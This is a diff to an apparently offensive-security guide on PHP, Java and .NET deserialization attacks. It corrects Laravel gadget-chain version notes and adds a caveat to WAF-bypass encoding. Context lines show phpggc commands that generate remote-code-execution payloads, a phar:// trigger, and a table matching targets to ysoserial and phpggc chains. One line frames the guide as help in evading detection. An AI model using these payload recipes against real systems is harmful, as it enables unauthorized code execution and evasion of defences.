@@ -185,7 +185,7 @@ is_dir("phar://" . $userControlledPath);
 ```bash
 phpggc -l  # List all available chains
 
-# Laravel RCE -- PendingBroadcast + Dispatcher, works 5.5 through 9.x
+# Laravel RCE chains -- each RCEn has its own version range; check with phpggc -i Laravel/RCEn
 phpggc Laravel/RCE1 system 'id' -b        # -b = base64
 phpggc Laravel/RCE10 system 'id' -s      # -s = soft URL-encode (-u full URL-encode, -f fast-destruct)
 phpggc -i Laravel/RCE10                   # show the chain's affected version range
@@ -505,6 +505,8 @@ def handler(event, context):
 
 ### WAF and Filter Bypass
 
+These only work when the application itself decodes the same layers (for example it base64-decodes twice, or gunzips the value) before deserializing. Match the app's own decoding chain.
+
 ```bash
 # Double Base64 -- changes byte pattern
 cat payload.bin | base64 | base64 > double_encoded.txt
@@ -594,7 +596,7 @@ Understanding defensive detection helps you craft payloads that avoid alerts.
 |---|---|---|---|
 | Java, Commons Collections 3.x | ysoserial | `CommonsCollections1`-`7` | URLDNS first |
 | Java, unknown classpath | ysoserial | `URLDNS` then error-based enumeration | DNS callback |
-| PHP Laravel 5.x-9.x | phpggc | `Laravel/RCE1`-`RCE10` | DNS or sleep |
+| PHP Laravel (range per chain, `phpggc -i`) | phpggc | `Laravel/RCE1`-`RCE10` | DNS or sleep |
 | PHP before 8.0, file upload + file op | phpggc | `-p phar -pp header.jpg` polyglot | phar:// trigger |
 | .NET BinaryFormatter | ysoserial.net | `TypeConfuseDelegate` | Process or DNS |
 | .NET ViewState, known key | ysoserial.net | `-p ViewState` with key params | Blind exec |
